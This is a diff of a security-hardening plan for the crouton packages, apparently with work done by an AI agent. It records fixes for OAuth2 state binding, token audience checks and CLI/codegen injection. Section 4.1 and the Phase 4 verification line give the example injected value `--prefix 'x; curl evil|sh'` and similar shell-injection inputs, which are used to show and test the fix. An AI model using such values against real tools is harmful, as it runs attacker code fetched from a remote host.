@@ -2,7 +2,7 @@
 
 |                  |                                                                                |
 | ---------------- | ------------------------------------------------------------------------------ |
-| **Status**       | 🔄 Phase 1 in review (PR #710); Phases 2–6 pending                              |
+| **Status**       | 🔄 Phase 1 merged (PR #710); Phase 2 in review (PR #712); Phases 3–6 pending   |
 | **Scope**        | The published `@ghentcdh/crouton-*` packages + the apps/templates they generate |
 | **Last updated** | 2026-11-30                                                                     |
 | **Related**      | `~/.opencode/plan/plan-security-hardening.md` (smartparrot deployment — consumer side) |
@@ -50,7 +50,7 @@ how clever the exploit is.
 
 ---
 
-## Phase 1 — Fail-closed authorization + object-level bugs (highest leverage) — ✅ done, in review (PR #710)
+## Phase 1 — Fail-closed authorization + object-level bugs (highest leverage) — ✅ done (PR #710, merged)
 
 These four items fix issues that affect **every** downstream app. Ship them together as a security
 alpha.
@@ -194,9 +194,9 @@ is the safe behavior; keep it and add a test asserting unknown keys are dropped.
 
 ---
 
-## Phase 2 — Authentication / session — ⏳ pending
+## Phase 2 — Authentication / session — ✅ done, in review (PR #712)
 
-### 2.1 OAuth2 `state` + callback binding (login CSRF / session fixation) — ⏳ pending
+### 2.1 OAuth2 `state` + callback binding (login CSRF / session fixation) — ✅ done (PR #712)
 
 - **No `state` is sent** by the OAuth2 guard/strategies
   (`libs/auth-nest/src/lib/strategies/*.strategy.ts`, `provider-oauth2.guard.ts:11-25`) — documented
@@ -209,14 +209,14 @@ is the safe behavior; keep it and add a test asserting unknown keys are dropped.
 and bind the callback token to that attempt (nonce) so an attacker cannot force a victim's browser
 to adopt the attacker's session. Update the docs (remove the "not sent yet" caveat).
 
-### 2.2 Keycloak audience check — ⏳ pending
+### 2.2 Keycloak audience check — ✅ done (PR #712)
 
 `libs/auth/src/lib/presets.ts:24-31` sets `rolesClaim` but no `audience`, so `verifier.ts:32` never
 validates `aud` — a token minted for any client in the same realm is accepted. Add an `audience`
 (or `azp` allow-list) to the Keycloak preset. Also pass an explicit `algorithms` allow-list to
 `jwtVerify` in `libs/auth/src/lib/verifier.ts:20-42` as defense in depth.
 
-### 2.3 Stop swallowing verifier errors — ⏳ pending
+### 2.3 Stop swallowing verifier errors — ✅ done (PR #712)
 
 `libs/auth-nest/src/lib/auth-middleware.guard.ts:57-66` catches **all** verifier/JWKS errors and
 continues with `req.user = undefined`, returning `true`. Combined with fail-open (1.1) a broken
@@ -225,17 +225,31 @@ verifier silently turns guarded routes public and outages are hidden.
 **Fix:** distinguish "no token" (leave unauthenticated) from "token present but verification failed"
 (401). Log verification failures.
 
-### 2.4 `roles.byEmail` should require a verified email — ⏳ pending
+### 2.4 `roles.byEmail` should require a verified email — ✅ done (PR #712)
 
 `libs/auth/src/lib/claim-mapping.ts:46-51` grants roles purely on the `email` claim, with the
 `email_verified === false` rejection applied only when `allowedDomains` is configured
 (`claim-mapping.ts:68-74`). Require `email_verified === true` before applying `byEmail` roles.
 
-### 2.5 Document the token model (and plan a BFF option) — ⏳ pending
+### 2.5 Document the token model (and plan a BFF option) — ✅ done (PR #712; BFF itself still open)
 
 Session JWT + OIDC tokens live in `localStorage` (`libs/auth-vue/src/lib/use-auth.ts:6,104,126-129`),
 so any XSS steals a full session. Keep for now, document loudly, and offer an httpOnly-cookie/BFF
 integration in a later release. (Cross-reference the consumer plan `plan-security-hardening.md` §2/§7.)
+
+---
+
+### Phase 2 — what shipped (PR #712, branch `claude/feat/security-phase2-auth-main`, based on `main`)
+
+| Item | Commit | What changed | Deviation from the proposal above |
+| ---- | ------ | ------------ | --------------------------------- |
+| 2.4 | `fix(auth)!: require email_verified for roles.byEmail` | `mapClaims` applies `byEmail` only when `email_verified === true`. Docs updated. | **Breaking for Microsoft Entra**, whose tokens usually omit `email_verified` → use `rolesClaim` (app roles) there. |
+| 2.2 | `fix(auth): pin keycloak tokens to the client and allow-list algorithms` | New preset field `authorizedParty`; Keycloak sets it to the client id; verifier requires `azp === clientId` or `aud` ∋ clientId. `jwtVerify` gets an asymmetric `algorithms` allow-list (`OIDC_ALGORITHMS`). | `azp` instead of `audience`: Keycloak access tokens carry `aud: "account"`, so a plain audience check would reject valid tokens. |
+| 2.3 | `fix(auth-nest): surface verifier failures instead of swallowing them` | Verifier: token errors (expired, bad signature, alg, claims, no matching key) → `null`; anything else (JWKS unreachable/timeout) is rethrown. Middleware: `UnauthorizedException` → anonymous + `WARN` when a bearer was sent; any other error → `ERROR` log + **503**. Docs section "Invalid tokens and verifier failures". | Invalid tokens do **not** get 401 at the middleware: the frontend probes `/_app/auth` with its stored token, so an expired token would disable login. Protected routes still 401 via the fail-closed guard (1.1, PR #710). |
+| 2.1 | `fix(auth)!: bind server-side OAuth2 logins to the browser with state` | `auth-vue`: random base64url `state` per server login in `sessionStorage`, sent as `/login?state=`; `consumeLoginState()` one-shot check. `crouton-vue` callback only adopts `#token=` when state matches (else `/auth/login?error=invalid_state`). `auth-nest`: login requires a well-formed `state` (400 otherwise), forwarded via `getAuthenticateOptions`; callback echoes it into the fragment. `passport-openidconnect` gets a stateless `echoStateStore` (its default needed express-session). | State is generated by the browser and verified there (stateless backend) instead of a server-side store; no separate nonce. **Breaking:** frontend + backend must be upgraded together. Not tested against a live IdP (unit tests + dev provider only). |
+| 2.5 | `docs(auth): document the token model` | "Token model & security" table in `3.backend/authentication.md` (storage, state binding, revocation = TTL, secret rotation, CSP advice). | BFF/httpOnly cookie remains a follow-up. |
+
+**Verified:** `lint,typecheck,test` for auth, auth-nest, auth-vue, crouton-vue, crouton-api; example backend: `/_app/auth` 200 with no / invalid bearer (warn logged), `/_app/me` with dev token 200.
 
 ---
 
@@ -273,9 +287,9 @@ slots.
 
 ---
 
-## Phase 4 — CLI / codegen injection — ⏳ pending
+## Phase 4 — CLI / codegen injection — ✅ done, in review (PR #714)
 
-### 4.1 Shell injection in `create-crouton` — ⏳ pending
+### 4.1 Shell injection in `create-crouton` — ✅ done (PR #714)
 
 `packages/create-crouton/src/runner.ts:563` interpolates `prefix` (from `--prefix`) into an
 `execSync` shell string; `cleanPath` (`runner.ts:59-67`) blocks `..`/absolute paths but not shell
@@ -285,24 +299,37 @@ metacharacters → `--prefix 'x; curl evil|sh'` runs arbitrary commands.
 Same treatment for `packages/crouton-codegen/src/prisma-shell.ts:62` (drop `shell: true` on Windows
 by resolving `.cmd` explicitly).
 
-### 4.2 Validate the project name — ⏳ pending
+### 4.2 Validate the project name — ✅ done (PR #714)
 
 `packages/create-crouton/src/runner.ts:253-261` never validates `name`, unlike
 `add-project.ts:50,143-156` (`NAME_RE = /^[a-z][a-z0-9-]*$/`). A name with `../` escapes the target
 dir, and template rendering (`lib/render.ts:4-8`) is non-escaping, so `"`/newlines inject into
 generated `package.json`/`nx.json`/compose/Dockerfiles. Apply `NAME_RE` and escape template values.
 
-### 4.3 `create datasource` flags bypass validation — ⏳ pending
+### 4.3 `create datasource` flags bypass validation — ✅ done (PR #714)
 
 `packages/crouton-cli/src/create-datasource/runner.ts:66-89` validates `--name` only in the
 interactive prompt; the flag path is unvalidated and flows into paths and generated TypeScript
 (`datasource-scaffold.ts:98,128`). `--url-env` is interpolated unescaped into generated code
 (`datasource-scaffold.ts:181,224`). Validate both with the same name regex / env-var regex.
 
-### 4.4 `serializeSchemaTs` interpolation — ⏳ pending
+### 4.4 `serializeSchemaTs` interpolation — ✅ done (PR #714)
 
 `packages/crouton-codegen/src/serialize.ts:13-17` interpolates `exportName`/`importPath` into
 generated TS unescaped. Config-controlled today, but escape/validate before it becomes reachable.
+
+---
+
+### Phase 4 — what shipped (PR #714, branch `claude/fix/security-phase4-cli`)
+
+| Item | Commit | What changed | Deviation from the proposal above |
+| ---- | ------ | ------------ | --------------------------------- |
+| 4.1 | `fix(create-crouton): reject shell metacharacters in layout paths and names` + `fix(crouton-codegen): quote spawn args when Windows needs a shell` | `cleanPath` (all layout flags incl. `--prefix`) only allows `[A-Za-z0-9._/-]`. `runProcess` quotes args for cmd.exe when `shell: true` (Windows). | **Validate at the boundary instead of `execFileSync`**: `pnpm`/`npx` are `.cmd` shims on Windows and Node refuses to spawn `.cmd` without a shell (CVE-2024-27980), so `shell: true` cannot be dropped there. `%VAR%` expansion is not neutralised (`ponytail:` note) — args are developer paths. |
+| 4.2 | (same create-crouton commit) | `runCreate` rejects names not matching `PROJECT_NAME_RE = /^[a-z0-9][a-z0-9._-]*$/` (npm-style). | No escaping added to `render()`: every interpolated user value (name, layout paths) is now charset-restricted, so nothing can break out. |
+| 4.3 | `fix(crouton-cli): validate create datasource --name and --url-env flags` | `--name` checked with the prompt's regex; `--url-env` must be an env var name (`/^[A-Za-z_][A-Za-z0-9_]*$/`). | — |
+| 4.4 | `fix(crouton-codegen): refuse unsafe values in serializeSchemaTs` | `exportName` must be a JS identifier; `importPath` may not contain `'`, `\`, CR/LF → throws. | Reject instead of escape (keeps single-quote output byte-identical for existing files). |
+
+**Verified:** `lint,typecheck,test` for create-crouton (no test target), crouton-cli, crouton-codegen, crouton-api; regex sanity check (`x; curl evil\|sh`, `$(id)`, backticks, spaces rejected). **Not run:** `node tools/scaffold-smoke.mjs`.
 
 ---
 
